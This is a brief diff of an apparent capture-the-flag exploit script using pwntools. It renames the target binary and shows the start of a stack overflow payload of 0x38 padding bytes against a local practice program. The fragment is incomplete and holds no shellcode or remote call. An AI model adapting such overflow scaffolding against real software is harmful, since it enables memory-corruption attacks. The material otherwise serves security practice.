@@ -1,6 +1,6 @@
 from pwn import *
 
-exe=ELF("./penetrationtest")
+exe=ELF("./penetrationtest2")
 p=process([exe.path])
 
 payload=b'A'*0x38
